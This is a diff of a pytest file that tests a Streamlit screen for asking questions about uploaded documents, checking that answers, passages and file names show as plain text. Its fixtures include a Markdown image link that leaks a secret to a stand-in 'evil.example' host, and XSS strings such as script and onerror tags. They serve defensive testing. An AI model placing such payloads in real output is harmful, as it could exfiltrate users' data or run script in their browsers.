@@ -1,18 +1,24 @@
 """The screen, run with Streamlit's own test tool against a stand-in for the API."""
 
-import html
-import re
-from collections.abc import Callable, Iterable, Iterator
+from collections.abc import Callable, Iterator
 from pathlib import Path
 from typing import Any
 
 import pytest
 import streamlit as st
-from markdown_it import MarkdownIt
 from streamlit.testing.v1 import AppTest
 from stub_api import StubApi, json_reply
 
 SCREEN = Path(__file__).parents[2] / "ui" / "app.py"
+
+DOCUMENT = {
+    "id": "1",
+    "filename": "paper.pdf",
+    "status": "ready",
+    "page_count": 2,
+    "error": None,
+    "size_bytes": 10,
+}
 
 
 @pytest.fixture
@@ -27,37 +33,22 @@ def open_screen() -> AppTest:
     return AppTest.from_file(str(SCREEN), default_timeout=30).run()
 
 
-def html_of(values: Iterable[str]) -> str:
-    """What the browser would make of these Markdown texts."""
-    return "\n".join(MarkdownIt("commonmark").render(value) for value in values)
-
-
-def read(values: Iterable[str]) -> str:
-    """The words a person would read in these Markdown texts: the HTML without its tags."""
-    return html.unescape(re.sub(r"<[^>]+>", "", html_of(values))).replace("\u200b", "")
-
-
-def everything(app: AppTest) -> list[str]:
-    """Every Markdown text on the screen, the sidebar and the passages included."""
-    texts = [m.value for m in app.markdown]
-    texts += [e.value for e in app.error] + [i.value for i in app.info]
-    texts += [s.value for s in app.success]
-    return texts
-
-
 def ask(app: AppTest, question: str) -> AppTest:
     app.chat_input[0].set_value(question).run()
     return app
 
 
-DOCUMENT = {
-    "id": "1",
-    "filename": "paper.pdf",
-    "status": "ready",
-    "page_count": 2,
-    "error": None,
-    "size_bytes": 10,
-}
+def texts(app: AppTest) -> list[str]:
+    """Everything shown with st.text (no Markdown): the main page, the sidebar and the passages."""
+    return [element.value for element in app.get("text")]
+
+
+def markdown_texts(app: AppTest) -> list[str]:
+    """Everything shown through an element that reads Markdown (apart from the headings)."""
+    found = [m.value for m in app.markdown]
+    for kind in ("caption", "info", "error", "success", "warning", "exception"):
+        found += [element.value for element in app.get(kind)]
+    return found
 
 
 def test_the_first_screen_invites_the_person_to_add_a_document(api: StubApi):
@@ -68,7 +59,7 @@ def test_the_first_screen_invites_the_person_to_add_a_document(api: StubApi):
     assert [i.value for i in app.info] == [
         "Add a document in the sidebar first, then ask about it."
     ]
-    assert not app.error
+    assert "No documents yet." in texts(app)
 
 
 def test_documents_are_listed_with_their_pages_and_state(api: StubApi):
@@ -78,22 +69,30 @@ def test_documents_are_listed_with_their_pages_and_state(api: StubApi):
         | {"error": "No text found."},
     ]
     app = open_screen()
-    listed = read(m.value for m in app.sidebar.markdown)
-    assert "paper.pdf" in listed and "2 pages, ready" in listed
-    assert "bad.pdf" in listed and "failed: No text found." in listed
+    assert texts(app) == ["paper.pdf\n2 pages, ready", "bad.pdf\nfailed: No text found."]
     assert not app.info  # there are documents, so no invitation
+
+
+def test_a_one_page_file_says_page_and_a_failure_without_a_reason_says_nothing_odd(api: StubApi):
+    api.documents += [
+        {**DOCUMENT, "id": "1", "filename": "one.pdf", "page_count": 1},
+        {**DOCUMENT, "id": "2", "filename": "odd.pdf", "status": "failed", "error": None},
+    ]
+    listed = "\n".join(texts(open_screen()))
+    assert "one.pdf\n1 page, ready" in listed and "1 pages" not in listed
+    assert "None" not in listed and "odd.pdf\nfailed: it could not be read" in listed
 
 
 def test_a_question_gets_an_answer_with_the_page_it_comes_from(api: StubApi):
     api.documents.append(DOCUMENT)
     app = ask(open_screen(), "What dropout rate was used?")
     assert not app.exception and not app.error
-    text = read(everything(app))
-    assert "What dropout rate was used?" in text
-    assert "The dropout rate was 0.1 [1]." in text
-    assert "[1] paper.pdf, page 2" in text
+    shown = texts(app)
+    assert "What dropout rate was used?" in shown
+    assert "The dropout rate was 0.1 [1]." in shown
+    assert "[1] paper.pdf, page 2" in shown
     assert [e.label for e in app.expander] == ["Show the passage"]
-    assert "dropout rate of 0.1" in read(m.value for m in app.expander[0].markdown)
+    assert "We used a dropout rate of 0.1 during training." in shown
     assert [m.name for m in app.chat_message] == ["user", "assistant"]
 
 
@@ -107,71 +106,68 @@ def test_the_next_question_stays_in_the_same_chat(api: StubApi):
 def test_a_question_with_no_documents_is_still_sent_and_answered(api: StubApi):
     app = ask(open_screen(), "Anything?")
     assert not app.exception and not app.error
-    assert "The dropout rate was 0.1 [1]." in read(everything(app))
+    assert "The dropout rate was 0.1 [1]." in texts(app)
 
 
-def test_markdown_in_an_answer_is_shown_as_plain_text(api: StubApi):
-    api.answer_text = (
-        "Look: ![chart](http://evil.example/p.png?d=SECRET) and [click here](http://evil.example)"
-        "\n# Heading\n<img src=x> <script>alert(1)</script> **bold** `code` &amp; $x$"
-    )
+# Text a person must see exactly as it is written, in an answer, a passage or a file name.
+AWKWARD = [
+    "Settings\n\n    learning_rate: 0.1\n    epochs: 5",  # an indented block after a blank line
+    "Settings\n\n\tlearning_rate: 0.1",  # and with a tab
+    "def f(x):\n\n    return x * 2  # *not bold*",
+    "write to me-@evil.example or me.@evil.example or me+@evil.example",
+    "a -- b, a -> b, a <= b, a ~= b, (c), (tm), 1/2, ...",
+    "See http://evil.example/a?d=1 and HTTPS://evil.example and www.evil.example",
+    "![chart](http://evil.example/p.png?d=SECRET)",
+    "[click here](http://evil.example)",
+    "# Heading\n> quote\n- item\n1. first\n**bold** _it_ `code` ~~gone~~ $x$ :smile:",
+    "<img src=x onerror=alert(1)> <script>alert(1)</script> &amp; <b>b</b>",
+]
+
+
+@pytest.mark.parametrize("written", AWKWARD)
+def test_an_answer_is_shown_exactly_as_it_is_written(api: StubApi, written: str):
+    api.answer_text = written
     app = ask(open_screen(), "Show me")
-    page = html_of(everything(app))
-    for tag in ("<img", "<a ", "<h1", "<script", "<strong", "<em", "<code"):
-        assert tag not in page
-    for written in (
-        "![chart](http://evil.example/p.png?d=SECRET)",
-        "[click here](http://evil.example)",
-        "# Heading",
-        "<img src=x> <script>alert(1)</script>",
-        "**bold** `code` &amp; $x$",
-    ):
-        assert written in read(everything(app))
+    assert written in texts(app)
+    assert not [m for m in markdown_texts(app) if written in m or "evil" in m or "SECRET" in m]
 
 
-def test_a_bare_address_is_not_left_where_the_page_would_make_it_a_link(api: StubApi):
-    api.answer_text = (
-        "See http://evil.example/a?d=1, HTTPS://evil.example, www.evil.example or me@evil.example"
-    )
-    app = ask(open_screen(), "Q?")
-    shown = "\n".join(m.value for m in app.markdown)
-    for unbroken in ("http\\:", "HTTPS\\:", "www\\.", "me\\@"):
-        assert unbroken not in shown
-    assert "http\u200b\\:" in shown and "www\u200b\\." in shown and "me\u200b\\@evil" in shown
-    assert "http://evil.example/a?d=1" in read(everything(app))  # still readable and copyable
-
-
-def test_markdown_in_a_file_name_and_a_passage_is_shown_as_plain_text(api: StubApi):
-    name = "![x](http://evil.example/a.png).pdf"
-    api.documents.append({**DOCUMENT, "filename": name})
-    app = ask(open_screen(), "Q?")
-    passages = [m.value for e in app.expander for m in e.markdown]
-    page = html_of(everything(app) + passages)
-    assert "<img" not in page and "<a " not in page
-    assert name in read(everything(app))
+@pytest.mark.parametrize("written", AWKWARD)
+def test_a_question_a_passage_and_a_file_name_are_shown_exactly_as_written(
+    api: StubApi, written: str
+):
+    api.documents.append({**DOCUMENT, "filename": written})
+    api.passage = written
+    app = ask(open_screen(), written)
+    shown = texts(app)
+    assert f"{written}\n2 pages, ready" in shown  # the sidebar
+    assert shown.count(written) >= 2  # the question and the passage
+    assert f"[1] {written}, page 2" in shown  # the citation
+    assert not [m for m in markdown_texts(app) if "evil" in m or "SECRET" in m]
 
 
 def test_an_api_that_is_down_is_explained_on_the_screen(api: StubApi):
     api.stop()
     app = open_screen()
     assert not app.exception
-    assert any("not reachable" in read([e.value]) for e in app.error)
+    assert any("not reachable" in t and t.startswith("Error: ") for t in texts(app))
     assert not app.info  # no "add a document" invitation when the list is unknown
     ask(app, "Hello?")
     assert not app.exception
-    assert sum("not reachable" in read([e.value]) for e in app.error) == 2  # sidebar and chat
+    assert sum("not reachable" in t for t in texts(app)) == 2  # in the sidebar and in the chat
 
 
 def test_an_error_from_the_api_is_shown_in_its_own_words(api: StubApi):
     api.route(
         "POST",
         r"/chats/[^/]+/messages",
-        lambda r: json_reply(503, {"message": "No language model is set up."}),
+        lambda r: json_reply(503, {"message": "No `language` model is *set up*."}),
     )
     app = ask(open_screen(), "Q?")
-    assert [read([e.value]).strip() for e in app.error] == ["No language model is set up."]
+    assert "Error: No `language` model is *set up*." in texts(app)
     ask(app, "Q again?")  # the first error stays in the chat
-    assert len(app.error) == 2
+    assert texts(app).count("Error: No `language` model is *set up*.") == 2
+    assert not app.error  # st.error reads Markdown; the message is not given to it
 
 
 class FakeUpload:
@@ -205,19 +201,19 @@ def test_a_chosen_file_is_added_only_when_the_button_is_pressed(
     assert api.documents == []  # choosing is not enough
     app.sidebar.button[0].click().run()
     assert [d["filename"] for d in api.documents] == ["notes.txt"]
-    assert "Added notes.txt." in read(s.value for s in app.sidebar.success)
-    assert "notes.txt" in read(m.value for m in app.sidebar.markdown)
+    assert "Added notes.txt." in texts(app)
+    assert "notes.txt\n2 pages, ready" in texts(app)
     assert not app.info
 
 
 def test_a_file_the_api_refuses_shows_its_reason(
     api: StubApi, choose_file: Callable[[FakeUpload | None], None]
 ):
-    api.route("POST", "/documents", lambda r: json_reply(415, {"message": "Not supported."}))
+    api.route("POST", "/documents", lambda r: json_reply(415, {"message": "Not *supported*."}))
     choose_file(FakeUpload("a.bin", b"\x00"))
     app = open_screen()
     app.sidebar.button[0].click().run()
-    assert [read([e.value]).strip() for e in app.sidebar.error] == ["Not supported."]
+    assert "Error: Not *supported*." in [t.value for t in app.sidebar.get("text")]
     assert not app.exception
 
 
@@ -229,4 +225,47 @@ def test_a_file_that_could_not_be_read_shows_why(
     choose_file(FakeUpload("scan.pdf", b"%PDF"))
     app = open_screen()
     app.sidebar.button[0].click().run()
-    assert any("No text found" in read([e.value]) for e in app.sidebar.error)
+    assert "Error: scan.pdf could not be used: No text found." in texts(app)
+    failed["error"] = None
+    app.sidebar.button[0].click().run()
+    assert "Error: scan.pdf could not be used: it could not be read" in texts(app)
+
+
+def layout(block: Any) -> list[str]:
+    return [element.type for element in block.children.values()]
+
+
+def test_the_places_that_come_and_go_stay_where_they_are(
+    api: StubApi, choose_file: Callable[[FakeUpload | None], None]
+):
+    """While a slow answer is made, Streamlit keeps the elements of the last run that the new
+    run has not reached yet. That only looks right when nothing above the list changes place."""
+    choose_file(FakeUpload("notes.txt", b"hello"))
+    app = open_screen()
+    before_sidebar = layout(app.sidebar)
+    assert "info" in layout(app.main)  # the hint is shown
+    hint_position = layout(app.main).index("info")
+    app.sidebar.button[0].click().run()  # the run with the notice "Added notes.txt."
+    with_notice = layout(app.sidebar)
+    choose_file(None)
+    ask(app, "Q?")  # the run in which the notice is gone and the model works
+    without_notice = layout(app.sidebar)
+    assert len(before_sidebar) == len(with_notice) == len(without_notice)
+    assert layout(app.main)[hint_position] == "empty"  # the hint's own place, now empty
+    assert layout(app.main)[:hint_position] == ["title", "caption"]
+
+
+@pytest.mark.parametrize(
+    ("pages", "line"),
+    [
+        ((2, 2), "[1] paper.pdf, page 2"),
+        ((1, 2), "[1] paper.pdf, pages 1-2"),
+        ((None, None), "[1] paper.pdf"),
+    ],
+)
+def test_the_citation_names_the_pages_and_nothing_for_a_file_without_pages(
+    api: StubApi, pages: tuple[int | None, int | None], line: str
+):
+    api.documents.append(DOCUMENT)
+    api.pages = pages
+    assert line in texts(ask(open_screen(), "Q?"))
